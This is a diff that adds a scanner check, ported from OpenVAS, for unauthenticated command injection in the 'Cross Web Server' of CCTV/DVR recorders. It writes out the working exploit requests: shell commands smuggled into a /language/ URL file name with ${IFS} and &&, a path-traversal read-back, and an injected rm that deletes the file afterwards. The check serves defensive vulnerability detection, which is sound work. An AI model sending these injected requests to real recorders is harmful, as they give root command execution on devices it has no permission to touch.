@@ -1,0 +1,137 @@
+# CCTV-DVR "Cross Web Server" command injection in the language-file URL (no CVE)
+#
+# The embedded "Cross Web Server" of many white-label CCTV/DVR recorders passes the file name of
+# /language/<name> to a shell (it builds a `tar` command line), so ${IFS}-separated commands chained
+# with && run as root on the recorder. The web root is /mnt/mtd, so a file written to the current
+# directory can be read back with a path traversal request.
+#
+# This feed RUNS A COMMAND that writes a file on the target, so it is tagged `destructive` and only
+# runs when the scan request sets allow_destructive: true. The file (`test`, holding a number) is
+# removed again by a second injected `rm` request.
+#
+# Detection (QoD 97):
+#   1. GET / must answer with "Server: Cross Web Server".
+#   2. GET /language/Swedish${IFS}&&echo${IFS}$((a*b))>test&&tar${IFS}/string.js must answer
+#      "Cross couldn't find this file" (the source holds a*b, never the product).
+#   3. GET /../../../../../../../mnt/mtd/test (raw, verbatim) must return exactly the product the shell
+#      computed: proof that the injected command ran.
+#   4. GET /language/Swedish${IFS}&&rm${IFS}test&&tar${IFS}/string.js deletes the file.
+#
+# Better than the NASL (2016/gb_multiple_cctv_dvr_remote_code_exec_vuln.nasl): the shell computes a
+# per-run product instead of echoing the constant 1, so a server that serves a static "1" file or
+# echoes the request cannot match.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_multiple_cctv_dvr_remote_code_exec_vuln.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.807674, GPL-2.0-only).
+uid: ff2b85cc-c7bf-46f0-8dea-a967f8bc9a08
+name: "CCTV-DVR Cross Web Server language URL command injection"
+description: |
+  The "Cross Web Server" built into many CCTV and DVR recorders from several vendors runs the file name of a
+  /language/ request through a shell, which lets a remote unauthenticated attacker execute commands as root on the
+  recorder.
+
+  This check is destructive, because the injected command writes a file on the device: it is skipped unless the scan
+  request sets allow_destructive. It first requires the "Cross Web Server" banner, then injects a command that
+  stores a per-run arithmetic result in a file, reads that file back through the web root with a traversal request
+  and compares the content with the product, and finally injects a second command that deletes the file. A
+  matching product confirms that the command ran.
+cves: []
+severity: critical
+confidence_base: 0.30
+category: rce
+tags: [cctv, dvr, cross-web-server, rce, intrusive, destructive]
+services: [http, https]
+ports: [82]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/exploits/39596"
+  - "OpenVAS/Greenbone NASL 2016/gb_multiple_cctv_dvr_remote_code_exec_vuln.nasl (GPL-2.0-only)"
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ a: rand_int(100000, 999999), b: rand_int(100, 999) }'
+    store_as: m
+
+  - id: mint-prod
+    action: script
+    code: 'm.a * m.b'
+    store_as: prod
+
+  - id: init-write
+    action: set_var
+    var_name: wr
+    var_value: {banner: ""}
+
+  - id: init-read
+    action: set_var
+    var_name: rd
+    var_value: {banner: ""}
+
+  - id: banner
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET / HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: home
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(home.banner) == "string" { home.banner } else { "" };
+      b.contains("Server: Cross Web Server")
+    store_as: is_cross
+
+  - id: write
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "is_cross == true"
+    send: "GET /language/Swedish${IFS}&&echo${IFS}$(({{m.a}}*{{m.b}}))>test&&tar${IFS}/string.js HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: wr
+
+  - id: wrote
+    action: script
+    code: |
+      let b = if type_of(wr.banner) == "string" { wr.banner } else { "" };
+      is_cross == true && b.contains("Cross couldn't find this file")
+    store_as: injected
+
+  - id: read
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "injected == true"
+    send: "GET /../../../../../../../mnt/mtd/test HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: rd
+
+  - id: cleanup
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "injected == true"
+    send: "GET /language/Swedish${IFS}&&rm${IFS}test&&tar${IFS}/string.js HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: cl
+
+  - id: verify
+    action: script
+    code: |
+      let b = if type_of(rd.banner) == "string" { rd.banner } else { "" };
+      injected == true && (b.ends_with("\r\n\r\n" + prod + "\n") || b.ends_with("\r\n\r\n" + prod))
+    store_as: hit
+
+  - id: report
+    action: match
+    source: rd.banner
+    pattern: "\r\n\r\n[0-9]+\n?$"
+    condition: "hit == true"
+    on_match:
+      stop: true
+      finding:
+        title: "CCTV-DVR Cross Web Server executes commands injected in a /language/ URL"
+        description: "A command injected in the file name of a /language/ request ran on the recorder: the file it wrote contained the arithmetic result the shell computed. The file was removed again."
+        remediation: "Replace or update the recorder firmware, remove the device from the internet and restrict its web interface to a trusted network."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET /language/Swedish${IFS}&&echo${IFS}$(({{m.a}}*{{m.b}}))>test... then GET /../../../../../../../mnt/mtd/test returned {{prod}}"
